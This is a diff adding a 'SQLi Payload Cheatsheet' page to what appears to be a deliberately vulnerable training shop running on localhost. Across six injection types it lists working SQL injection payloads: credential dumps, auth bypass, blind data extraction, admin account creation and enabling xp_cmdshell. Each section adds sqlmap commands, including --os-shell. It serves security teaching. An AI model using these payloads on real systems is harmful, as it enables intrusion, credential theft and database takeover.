@@ -1,0 +1,242 @@
+@page
+@model CheatsheetModel
+@{
+    ViewData["Title"] = "Payload Cheatsheet";
+}
+
+<h2><i class="bi bi-card-list text-warning"></i> SQLi Payload Cheatsheet</h2>
+<p class="text-muted">All payloads confirmed working against VulnShop endpoints. Click any payload to copy.</p>
+
+<!-- ═══════════════════════ 1. CLASSIC IN-BAND ═══════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge classic">Classic In-Band</span>
+            <strong class="text-light ms-2">Product Search — <code>/search?q=</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-easy">Easy</span>
+            <a href="/search?q=test&mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th style="width:50%">Payload (insert as <code>q=</code>)</th><th>Expected Result</th><th>Notes</th></tr></thead>
+            <tbody>
+                <tr>
+                    <td><span class="payload-code">' OR '1'='1</span></td>
+                    <td class="text-success small">All products returned</td>
+                    <td class="text-muted small">Tautology — always true</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' OR 1=1--</span></td>
+                    <td class="text-success small">All products returned</td>
+                    <td class="text-muted small">MSSQL line comment</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,2,3,4,5,6,7--</span></td>
+                    <td class="text-info small">Row with "2" in Name field</td>
+                    <td class="text-muted small">Column count discovery</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,@@version,3,4,5,6,7--</span></td>
+                    <td class="text-info small">MSSQL version string</td>
+                    <td class="text-muted small">Server fingerprint</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables--</span></td>
+                    <td class="text-info small">All table names</td>
+                    <td class="text-muted small">Schema enumeration</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,column_name,3,4,5,6,7 FROM information_schema.columns WHERE table_name='Users'--</span></td>
+                    <td class="text-info small">Columns in Users table</td>
+                    <td class="text-muted small">Column enumeration</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,Username+':'+Password,3,4,5,6,7 FROM Users--</span></td>
+                    <td class="text-danger small">user:password pairs</td>
+                    <td class="text-muted small">Credential dump</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' UNION SELECT 1,FlagValue,3,4,5,6,7 FROM secret_flags--</span></td>
+                    <td class="text-warning small">CTF flags</td>
+                    <td class="text-muted small">Hidden data exfil</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/search?q=test&mode=vuln" --dbms=mssql -p q --dbs
+sqlmap -u "http://localhost:8080/search?q=test&mode=vuln" --dbms=mssql -p q -D VulnShopDB -T Users --dump</pre>
+    </div>
+</div>
+
+<!-- ═══════════════════════ 2. AUTH BYPASS ═══════════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge auth-bypass">Auth Bypass</span>
+            <strong class="text-light ms-2">Login — <code>POST /login</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-easy">Easy</span>
+            <a href="/login?mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th>Username Field</th><th>Password Field</th><th>Effect</th></tr></thead>
+            <tbody>
+                <tr>
+                    <td><span class="payload-code">admin'--</span></td>
+                    <td class="text-muted">anything</td>
+                    <td class="text-success small">Login as admin (password skipped)</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' OR '1'='1'--</span></td>
+                    <td class="text-muted">anything</td>
+                    <td class="text-success small">Login as first user in DB</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' OR 1=1--</span></td>
+                    <td class="text-muted">anything</td>
+                    <td class="text-success small">Same as above</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">jsmith'--</span></td>
+                    <td class="text-muted">anything</td>
+                    <td class="text-info small">Login as jsmith without password</td>
+                </tr>
+                <tr>
+                    <td><span class="payload-code">' OR 'x'='x</span></td>
+                    <td><span class="payload-code">' OR 'x'='x</span></td>
+                    <td class="text-success small">Both fields bypassed</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/login" --data="Username=admin&Password=x&Mode=vuln" --dbms=mssql --forms --level=3 --risk=2</pre>
+    </div>
+</div>
+
+<!-- ═══════════════════════ 3. UNION-BASED ═══════════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge union">UNION-based</span>
+            <strong class="text-light ms-2">Product Detail — <code>/product?id=</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-medium">Medium</span>
+            <a href="/product?id=1&mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th style="width:55%">Payload (insert as <code>id=</code>)</th><th>Expected Result</th></tr></thead>
+            <tbody>
+                <tr><td><span class="payload-code">1 ORDER BY 7--</span></td><td class="text-success small">No error (7 cols confirmed)</td></tr>
+                <tr><td><span class="payload-code">1 ORDER BY 8--</span></td><td class="text-danger small">Error — confirms 7 columns</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,2,3,4,5,6,7--</span></td><td class="text-info small">Cols 2,3 are reflected</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,@@version,@@servername,4,5,6,7--</span></td><td class="text-info small">Version + server name</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,Username,Password,Role,5,6,7 FROM Users--</span></td><td class="text-danger small">First user's credentials</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,Username,Password,Role,5,6,7 FROM Users WHERE Role='admin'--</span></td><td class="text-danger small">Admin credentials</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,FlagName,FlagValue,4,5,6,7 FROM secret_flags--</span></td><td class="text-warning small">CTF flags (first row)</td></tr>
+                <tr><td><span class="payload-code">0 UNION SELECT 1,FlagName,FlagValue,4,5,6,7 FROM secret_flags WHERE Id=2--</span></td><td class="text-warning small">Specific flag</td></tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/product?id=1&mode=vuln" --dbms=mssql -p id --technique=U -D VulnShopDB -T secret_flags --dump</pre>
+    </div>
+</div>
+
+<!-- ═══════════════════════ 4. BOOLEAN BLIND ════════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge blind-bool">Boolean Blind</span>
+            <strong class="text-light ms-2">Orders — <code>/orders?user=</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-medium">Medium</span>
+            <a href="/orders?user=admin&mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th style="width:55%">Payload (insert as <code>user=</code>)</th><th>Expected Result</th></tr></thead>
+            <tbody>
+                <tr><td><span class="payload-code">admin' AND 1=1--</span></td><td class="text-success small">Orders shown (TRUE)</td></tr>
+                <tr><td><span class="payload-code">admin' AND 1=2--</span></td><td class="text-danger small">No orders (FALSE)</td></tr>
+                <tr><td><span class="payload-code">admin' AND (SELECT COUNT(*) FROM secret_flags)>0--</span></td><td class="text-success small">TRUE → table has rows</td></tr>
+                <tr><td><span class="payload-code">admin' AND (SELECT LEN(FlagValue) FROM secret_flags WHERE Id=1)=30--</span></td><td class="text-muted small">Check if flag is 30 chars</td></tr>
+                <tr><td><span class="payload-code">admin' AND SUBSTRING((SELECT FlagValue FROM secret_flags WHERE Id=1),1,4)='FLAG'--</span></td><td class="text-success small">TRUE → flag starts with FLAG</td></tr>
+                <tr><td><span class="payload-code">admin' AND ASCII(SUBSTRING((SELECT FlagValue FROM secret_flags WHERE Id=1),6,1))=123--</span></td><td class="text-muted small">Extract ASCII of 6th char</td></tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/orders?user=admin&mode=vuln" --dbms=mssql -p user --technique=B --level=3 -D VulnShopDB -T secret_flags --dump</pre>
+    </div>
+</div>
+
+<!-- ═══════════════════════ 5. TIME-BASED BLIND ══════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge time-based">Time-based Blind</span>
+            <strong class="text-light ms-2">Profile — <code>/profile?username=</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-hard">Hard</span>
+            <a href="/profile?username=admin&mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th style="width:55%">Payload (insert as <code>username=</code>)</th><th>Expected Result</th></tr></thead>
+            <tbody>
+                <tr><td><span class="payload-code">admin'; WAITFOR DELAY '0:0:5'--</span></td><td class="text-warning small">5-second HTTP delay</td></tr>
+                <tr><td><span class="payload-code">'; WAITFOR DELAY '0:0:3'--</span></td><td class="text-warning small">3-second delay (no user needed)</td></tr>
+                <tr><td><span class="payload-code">'; IF (SELECT COUNT(*) FROM secret_flags)>0 WAITFOR DELAY '0:0:3'--</span></td><td class="text-warning small">Delay if flags exist</td></tr>
+                <tr><td><span class="payload-code">'; IF (SELECT SUBSTRING(password,1,1) FROM Users WHERE username='admin')='a' WAITFOR DELAY '0:0:3'--</span></td><td class="text-muted small">Delay if 1st char of pw is 'a'</td></tr>
+                <tr><td><span class="payload-code">'; IF ASCII(SUBSTRING((SELECT password FROM Users WHERE username='admin'),1,1))>96 WAITFOR DELAY '0:0:3'--</span></td><td class="text-muted small">Binary search on pw char</td></tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/profile?username=admin&mode=vuln" --dbms=mssql -p username --technique=T --time-sec=5 --level=5 -D VulnShopDB -T Users --dump</pre>
+    </div>
+</div>
+
+<!-- ═══════════════════════ 6. STACKED QUERIES ═══════════════════════════ -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header d-flex justify-content-between align-items-center">
+        <div>
+            <span class="vuln-type-badge stacked">Stacked Queries</span>
+            <strong class="text-light ms-2">Admin Users — <code>/admin/users?role=</code></strong>
+        </div>
+        <div>
+            <span class="difficulty-hard">Hard</span>
+            <a href="/admin/users?role=user&mode=vuln" class="btn btn-outline-danger btn-sm ms-2">Try it</a>
+        </div>
+    </div>
+    <div class="card-body p-0">
+        <table class="table table-dark table-sm cheatsheet-table mb-0">
+            <thead><tr><th style="width:55%">Payload (insert as <code>role=</code>)</th><th>Expected Effect</th></tr></thead>
+            <tbody>
+                <tr><td><span class="payload-code">user'; SELECT 1--</span></td><td class="text-info small">Confirms stacked queries work</td></tr>
+                <tr><td><span class="payload-code">user'; INSERT INTO Users(Username,Password,Email,Role) VALUES('pwned','pass','p@p.com','admin')--</span></td><td class="text-danger small">Creates admin account</td></tr>
+                <tr><td><span class="payload-code">user'; UPDATE Users SET Role='admin' WHERE Username='jsmith'--</span></td><td class="text-danger small">Privilege escalation</td></tr>
+                <tr><td><span class="payload-code">user'; INSERT INTO secret_flags(FlagName,FlagValue) VALUES('PLANTED','FLAG{you_own_the_db}')--</span></td><td class="text-warning small">Plant a fake flag</td></tr>
+                <tr><td><span class="payload-code">user'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE--</span></td><td class="text-danger small">Enable OS command execution</td></tr>
+            </tbody>
+        </table>
+    </div>
+    <div class="card-footer bg-dark">
+        <pre class="sql-panel small mb-0">sqlmap -u "http://localhost:8080/admin/users?role=user&mode=vuln" --dbms=mssql -p role --technique=S --level=3 --os-shell</pre>
+    </div>
+</div>
